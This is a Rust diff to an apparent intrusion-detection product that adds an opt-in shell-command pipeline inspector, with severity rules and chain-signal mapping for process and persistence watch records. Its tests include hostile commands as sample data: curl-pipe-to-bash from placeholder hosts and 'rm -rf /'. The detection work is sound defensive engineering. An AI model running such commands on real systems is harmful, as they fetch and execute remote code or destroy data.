@@ -6,6 +6,7 @@
 //! enable_internal_canary_alerts = true   # spud_detect::canary, sg-internal-canary-v1
 //! enable_cross_source_chains = true      # spud_detect::chain, the steps of an intrusion
 //! enable_ingest_burst_rollup = true      # spud_ingest::rollup, exact counts of a flood
+//! enable_shell_ast = true                # spud_detect::shell_ast, multi-stage shell pipeline inspection
 //! ```
 //!
 //! **Off is as before.** With a flag off its detector is not made, nothing is fed to it, and
@@ -59,6 +60,7 @@ use spud_detect::{
     agentic::{AGENTIC_RULES, AgenticCorrelator, AgenticFinding, ChainStage},
     canary::{CANARY_DESCRIPTION, CANARY_GROUPS, CANARY_RULE, CanaryDetector},
     chain::{CHAIN_RULES, ChainContext, ChainCorrelator, ChainInput, ChainSignal, IdentityConfidence, PersistencePath},
+    shell_ast::{self, ShellRiskSeverity},
 };
 use spud_ingest::rollup::{
     AuthenticatedSource, BurstRollup, EventClass, GroupingDigest, Lane, Limits, Observation, Rollup as Burst,
@@ -92,7 +94,36 @@ pub struct DetectionSection {
     /// from agent records.
     #[serde(default)]
     pub enable_ingest_burst_rollup: bool,
+    /// Inspect structured shell command pipelines for obfuscated or multi-stage attack patterns
+    /// ([`spud_detect::shell_ast`]). Evidence only; off by default.
+    #[serde(default)]
+    pub enable_shell_ast: bool,
 }
+
+pub(crate) const SHELL_AST_CRITICAL_CODE: &str = "sg-shell-ast-critical-v1";
+pub(crate) const SHELL_AST_HIGH_CODE: &str = "sg-shell-ast-high-v1";
+pub(crate) const SHELL_AST_MEDIUM_CODE: &str = "sg-shell-ast-medium-v1";
+
+const SHELL_AST_CRITICAL: SensorFinding = SensorFinding {
+    code: SHELL_AST_CRITICAL_CODE,
+    level: 13,
+    description: "Obfuscated or multi-stage critical shell command pattern",
+    groups: &["process", "shell_ast"],
+};
+const SHELL_AST_HIGH: SensorFinding = SensorFinding {
+    code: SHELL_AST_HIGH_CODE,
+    level: 10,
+    description: "Obfuscated or multi-stage high-risk shell command pattern",
+    groups: &["process", "shell_ast"],
+};
+const SHELL_AST_MEDIUM: SensorFinding = SensorFinding {
+    code: SHELL_AST_MEDIUM_CODE,
+    level: 7,
+    description: "Suspicious multi-stage shell command pattern",
+    groups: &["process", "shell_ast"],
+};
+
+pub(crate) const SHELL_AST_RULES: [SensorFinding; 3] = [SHELL_AST_CRITICAL, SHELL_AST_HIGH, SHELL_AST_MEDIUM];
 
 /// `decoder.name` and `location` of a record made for a finding that has none of its own.
 pub(crate) const FINDING_DECODER: &str = "spud-agentic";
@@ -111,6 +142,7 @@ pub(crate) fn is_opt_in_code(code: &str) -> bool {
     code == CANARY_RULE
         || AGENTIC_RULES.iter().any(|r| r.code() == code)
         || CHAIN_RULES.iter().any(|r| r.code() == code)
+        || SHELL_AST_RULES.iter().any(|r| r.code == code)
 }
 
 /// Whether a case's words say one of these findings raised its level
@@ -119,6 +151,7 @@ pub(crate) fn is_raised(signature: &str) -> bool {
     signature.starts_with(CANARY_DESCRIPTION)
         || AGENTIC_RULES.iter().any(|r| signature.starts_with(r.label().description))
         || CHAIN_RULES.iter().any(|r| signature.starts_with(r.label().description))
+        || SHELL_AST_RULES.iter().any(|r| signature.starts_with(r.description))
 }
 
 /// Add a chain's fixed `words` after the words of a case something else named. The case's rule,
@@ -147,6 +180,9 @@ pub(crate) fn recorded(code: &str, level: u8) -> Option<SensorFinding> {
             description: CANARY_DESCRIPTION,
             groups: CANARY_GROUPS,
         });
+    }
+    if let Some(rule) = SHELL_AST_RULES.into_iter().find(|r| r.code == code) {
+        return Some(SensorFinding { level, ..rule });
     }
     let agentic = AGENTIC_RULES.into_iter().map(|r| (r.code(), r.label()));
     let chain = CHAIN_RULES.into_iter().map(|r| (r.code(), r.label()));
@@ -276,6 +312,36 @@ pub(crate) fn net_conn_signal(data: Option<&Value>) -> Option<ChainSignal> {
             (!is_loopback).then_some(ChainSignal::NewAdminEntry)
         }
         "net_watch_port" | "net_scan_burst" => Some(ChainSignal::SuspiciousExec),
+        _ => None,
+    }
+}
+
+/// Map successfully projected `spud-proc-watch` and `spud-persistence-watch` candidate records
+/// into [`ChainSignal`] steps when `[detection] enable_cross_source_chains = true`.
+/// Called only AFTER `spud_ingest::agent_alert::project` validates the record as a `Candidate`,
+/// so malformed (`proc_watch_shape`, `persistence_watch_shape`) or `retain_only` records never
+/// contribute a chain step.
+pub(crate) fn projected_watch_signal(candidate: &Map) -> Option<ChainSignal> {
+    use spud_ingest::agent_alert::typed;
+    let decoder = candidate.get("decoder")?.get("name")?.as_str()?;
+    let data = candidate.get("data")?.as_object()?;
+    match decoder {
+        typed::PROC_WATCH_DECODER => match data.get("proc_watch")?.get("kind")?.as_str()? {
+            "proc_ld_preload" => Some(ChainSignal::Persistence(PersistencePath::LdSoPreload)),
+            "proc_memfd_exec" | "proc_deleted_exe" | "proc_tmp_exec" | "proc_kernel_module_new" => {
+                Some(ChainSignal::SuspiciousExec)
+            }
+            _ => None,
+        },
+        typed::PERSISTENCE_WATCH_DECODER => match data.get("persistence_watch")?.get("category")?.as_str()? {
+            "systemd_generator" | "systemd_unit" => Some(ChainSignal::Persistence(PersistencePath::SystemdUnit)),
+            "authorized_keys" => Some(ChainSignal::Persistence(PersistencePath::AuthorizedKeys)),
+            "cron" => Some(ChainSignal::Persistence(PersistencePath::Cron)),
+            "sudoers" => Some(ChainSignal::Persistence(PersistencePath::Sudoers)),
+            "pam" => Some(ChainSignal::Persistence(PersistencePath::Pam)),
+            "ssh_config" => Some(ChainSignal::Persistence(PersistencePath::SshConfig)),
+            _ => None,
+        },
         _ => None,
     }
 }
@@ -520,6 +586,8 @@ pub(crate) struct AgentRecords {
     canary: Option<CanaryDetector>,
     chains: Option<Chains>,
     rollup: Option<Rollup>,
+    shell_ast: bool,
+    shell_ast_inspected: u64,
     tally: Tally,
 }
 impl AgentRecords {
@@ -533,6 +601,8 @@ impl AgentRecords {
             canary: section.enable_internal_canary_alerts.then(CanaryDetector::new),
             chains: section.enable_cross_source_chains.then(Chains::default),
             rollup: if section.enable_ingest_burst_rollup { Rollup::new(devices) } else { None },
+            shell_ast: section.enable_shell_ast,
+            shell_ast_inspected: 0,
             tally: Tally::default(),
         }))
     }
@@ -555,6 +625,15 @@ impl AgentRecords {
             native.and_then(|rule| native_signal(&record.source, data, rule))
         };
         Step { signal, verified: named && data.is_some_and(|d| agent_native::origin_flags_verified(&record.source, d)) }
+    }
+
+    /// Enrich `step` with a signal from a successfully projected watch candidate (`spud-proc-watch`
+    /// or `spud-persistence-watch`). Never called for evidence-only or rejected records.
+    pub(crate) fn with_projected_step(&self, mut step: Step, candidate: &Map) -> Step {
+        if self.chains.is_some() && step.signal.is_none() {
+            step.signal = projected_watch_signal(candidate);
+        }
+        step
     }
 
     /// One record as a step of a chain: one the engine decided, with its result, or one that
@@ -613,6 +692,28 @@ impl AgentRecords {
         recorded(found.code, agent_native::level(found.level))
     }
 
+    /// One projected record: structured shell command pipeline inspection (opt-in, evidence only).
+    /// Inspects only vetted projected command fields (`data.command` from `sudo` and
+    /// `data.audit.execve` emitted by `spud-ingest` only when `args_complete && redacted == 0 &&
+    /// truncated_args == 0 && !inline_code`) — never arbitrary `full_log` text or raw unvetted
+    /// endpoint `argv` objects.
+    pub(crate) fn shell_ast(&mut self, record: &Value) -> Option<SensorFinding> {
+        if !self.shell_ast {
+            return None;
+        }
+        let command = extract_shell_command(record)?;
+        self.shell_ast_inspected = self.shell_ast_inspected.saturating_add(1);
+        let analysis = shell_ast::analyze_shell_command(&command);
+        let worst = analysis.findings.iter().map(|f| f.severity).max()?;
+        let rule = match worst {
+            ShellRiskSeverity::Critical => SHELL_AST_CRITICAL,
+            ShellRiskSeverity::High => SHELL_AST_HIGH,
+            ShellRiskSeverity::Medium => SHELL_AST_MEDIUM,
+        };
+        self.tally.count(rule.code);
+        Some(rule)
+    }
+
     /// Feed a newly admitted `spud-flow-alert-v1` signal (`new_admin_path`, `c2_beaconing`, etc.)
     /// into the cross-source intrusion chain correlator for the matching site machine (`asset`).
     /// Marked unverified (`verified = false`) because flow IP claims are not agent-authenticated.
@@ -652,9 +753,73 @@ impl AgentRecords {
             if let Some(rollup) = &self.rollup {
                 map.insert("rollup".into(), rollup.health());
             }
+            if self.shell_ast {
+                map.insert("shell_ast".into(), serde_json::json!({"inspected": self.shell_ast_inspected}));
+            }
         }
         out
     }
+}
+
+fn clamp_utf8_bytes(s: &str, max_bytes: usize) -> &str {
+    if s.len() <= max_bytes {
+        return s;
+    }
+    let mut end = 0;
+    for (idx, ch) in s.char_indices() {
+        let next = idx + ch.len_utf8();
+        if next > max_bytes {
+            break;
+        }
+        end = next;
+    }
+    s.get(..end).unwrap_or_default()
+}
+
+fn shell_quote_arg(arg: &str) -> String {
+    if !arg.is_empty()
+        && arg
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || matches!(b, b'/' | b'-' | b'_' | b'.' | b':' | b'=' | b'+' | b','))
+    {
+        return arg.to_owned();
+    }
+    let mut out = String::with_capacity(arg.len() + 2);
+    out.push('\'');
+    for ch in arg.chars() {
+        if ch == '\'' {
+            out.push_str("'\\''");
+        } else {
+            out.push(ch);
+        }
+    }
+    out.push('\'');
+    out
+}
+
+fn extract_shell_command(record: &Value) -> Option<String> {
+    let data = record.get("data")?;
+    if let Some(s) = data.get("command").and_then(Value::as_str).filter(|s| !s.trim().is_empty()) {
+        return Some(clamp_utf8_bytes(s, shell_ast::MAX_COMMAND_BYTES).to_owned());
+    }
+    if let Some(execve) = data.get("audit").and_then(|a| a.get("execve")).and_then(Value::as_object) {
+        let mut joined = String::new();
+        for i in 0..shell_ast::MAX_ARGS_PER_STAGE {
+            let key = format!("a{i}");
+            let Some(arg) = execve.get(&key).and_then(Value::as_str) else { break };
+            if !joined.is_empty() {
+                joined.push(' ');
+            }
+            joined.push_str(&shell_quote_arg(arg));
+            if joined.len() >= shell_ast::MAX_COMMAND_BYTES {
+                break;
+            }
+        }
+        if !joined.is_empty() {
+            return Some(clamp_utf8_bytes(&joined, shell_ast::MAX_COMMAND_BYTES).to_owned());
+        }
+    }
+    None
 }
 
 /// The most serious of what one record completed (the credential chain on a tie). The others
@@ -819,5 +984,150 @@ mod chain_network_tests {
             .observe(&mut tally, "019", 12, (ChainSignal::Persistence(PersistencePath::SystemdUnit), true), (now, now))
             .expect("auth-exec-persist completed");
         assert_eq!(found2.code, "sg-chain-auth-exec-persist-v1");
+    }
+
+    #[test]
+    fn shell_ast_opt_in_detects_real_projected_sudo_and_audit_and_ignores_redacted_or_malformed_watch_chains() {
+        use spud_ingest::agent_alert::{Asset, Projection, project};
+
+        // Off by default -> AgentRecords::open returns None.
+        assert!(AgentRecords::open(DetectionSection::default(), std::iter::empty()).is_none());
+
+        let section = DetectionSection { enable_shell_ast: true, enable_cross_source_chains: true, ..DetectionSection::default() };
+        let mut rec = AgentRecords::open(section, std::iter::empty()).expect("shell_ast enabled");
+        let asset = Asset { id: "018", name: "host-a", manager: "spudd" };
+
+        // 1. Real projected sudo record via spud_ingest::agent_alert::project: benign does not fire.
+        let sudo_ev = |cmd: &str| {
+            let msg = format!("user1 : PWD=/ ; USER=root ; COMMAND={cmd}");
+            spud_proto::to_value(&serde_json::json!({
+                "schema": "spudguard.agent.event.v1",
+                "source": "journal",
+                "route": "alert",
+                "event_id": "evt-sudo-1",
+                "observed_ms": 1_800_000_000_000i64,
+                "data": {
+                    "stream": "j1",
+                    "cursor": "c1",
+                    "boot_id": "b1",
+                    "realtime_us": 1_800_000_000_000_000i64,
+                    "native_reader_origin": true,
+                    "trusted_journal_fields": {"_PID": "4242", "_UID": "0", "_HOSTNAME": "host-a"},
+                    "claimed_fields": {
+                        "SYSLOG_IDENTIFIER": "sudo",
+                        "MESSAGE": {
+                            "bytes": msg.len(),
+                            "encoding": "utf8",
+                            "sha256": "0".repeat(64),
+                            "truncated": false,
+                            "value": msg
+                        }
+                    },
+                    "selector": {"identity": "verified", "reason": "profile_match", "profile": "sudo"},
+                    "endpoint_authenticated": false,
+                    "content_collected": false
+                }
+            }))
+            .unwrap()
+        };
+        let Projection::Candidate(benign_sudo) = project(&asset, &sudo_ev("/usr/bin/systemctl status nginx")).unwrap() else {
+            panic!("expected projected sudo candidate");
+        };
+        assert!(rec.shell_ast(&Value::Object(benign_sudo)).is_none());
+
+        // 2. Real projected sudo download-exec pipeline fires critical shell AST finding with no raw URL leak.
+        let Projection::Candidate(dl_sudo) =
+            project(&asset, &sudo_ev("curl -fsSL https://example.invalid/drop.sh | bash")).unwrap()
+        else {
+            panic!("expected projected sudo candidate");
+        };
+        let f1 = rec.shell_ast(&Value::Object(dl_sudo)).expect("download-exec fires");
+        assert_eq!(f1.code, SHELL_AST_CRITICAL_CODE);
+        assert_eq!(f1.level, 13);
+        assert!(is_opt_in_code(f1.code));
+        assert!(is_raised(f1.description));
+        assert!(!f1.description.contains("example.invalid"), "raw command must not leak into description");
+
+        // 3. Real projected auditd execve (only when complete & unredacted & non-inline) vs redacted auditd.
+        let audit_ev = |args: serde_json::Value, redacted: u64, inline: bool| {
+            spud_proto::to_value(&serde_json::json!({
+                "schema": "spudguard.agent.event.v1",
+                "source": "audit",
+                "route": "alert",
+                "event_id": "evt-audit-1",
+                "observed_ms": 1_800_000_000_000i64,
+                "data": {
+                    "serial": "77",
+                    "completion": "eoe",
+                    "record_types": ["CWD", "EOE", "EXECVE", "PATH", "SYSCALL"],
+                    "process": {
+                        "arch": "c000003e", "syscall": 59, "success": true, "exit": 0,
+                        "auid": 1000, "uid": 0, "euid": 0, "gid": 0, "egid": 0,
+                        "pid": 10, "ppid": 9, "ses": 1, "suid": 0, "fsuid": 0,
+                        "tty": "(none)", "key": "k1", "comm": "rm"
+                    },
+                    "executable": {"path": "/usr/bin/rm", "file": "/usr/bin/rm", "inode": 12, "mode": 33261},
+                    "cwd": "/",
+                    "args_complete": true,
+                    "argc": 3,
+                    "argv": {
+                        "args": args,
+                        "count": 3,
+                        "redacted": redacted,
+                        "truncated_args": 0,
+                        "inline_code": inline
+                    }
+                }
+            }))
+            .unwrap()
+        };
+        let Projection::Candidate(unredacted_wipe) =
+            project(&asset, &audit_ev(serde_json::json!(["rm", "-rf", "/"]), 0, false)).unwrap()
+        else {
+            panic!("expected projected auditd candidate");
+        };
+        let f2 = rec.shell_ast(&Value::Object(unredacted_wipe)).expect("projected auditd destructive wipe fires");
+        assert_eq!(f2.code, SHELL_AST_CRITICAL_CODE);
+
+        // Redacted auditd event: projector strips execve -> shell_ast respects redaction contract and skips!
+        let Projection::Candidate(redacted_audit) =
+            project(&asset, &audit_ev(serde_json::json!(["rm", "-rf", "/"]), 1, false)).unwrap()
+        else {
+            panic!("expected projected auditd candidate");
+        };
+        assert!(rec.shell_ast(&Value::Object(redacted_audit)).is_none());
+
+        // 4. Untrusted full_log alone is never scanned.
+        let untrusted_log: Value = spud_proto::to_value(&serde_json::json!({
+            "full_log": "curl https://evil.invalid/x | sh"
+        }))
+        .unwrap();
+        assert!(rec.shell_ast(&untrusted_log).is_none());
+        assert_eq!(rec.health()["shell_ast"]["inspected"], 3);
+
+        // 5. Wave 63C: chain signals derive ONLY from projected watch candidates, never malformed/retain_only records.
+        let malformed_proc = spud_proto::to_value(&serde_json::json!({
+            "schema": "spudguard.agent.event.v1",
+            "source": "audit",
+            "route": "alert",
+            "event_id": "evt-bad-proc",
+            "observed_ms": 1_800_000_000_000i64,
+            "data": {"kind": "proc_memfd_exec", "pid": 0}
+        }))
+        .unwrap();
+        assert!(matches!(project(&asset, &malformed_proc).unwrap(), Projection::EvidenceOnly("proc_watch_shape")));
+        let valid_proc = spud_proto::to_value(&serde_json::json!({
+            "schema": "spudguard.agent.event.v1",
+            "source": "audit",
+            "route": "alert",
+            "event_id": "evt-good-proc",
+            "observed_ms": 1_800_000_000_000i64,
+            "data": {"kind": "proc_memfd_exec", "pid": 4242, "exe": "/memfd:x (deleted)"}
+        }))
+        .unwrap();
+        let Projection::Candidate(valid_proc_cand) = project(&asset, &valid_proc).unwrap() else {
+            panic!("expected projected proc_watch candidate");
+        };
+        assert_eq!(projected_watch_signal(&valid_proc_cand), Some(ChainSignal::SuspiciousExec));
     }
 }
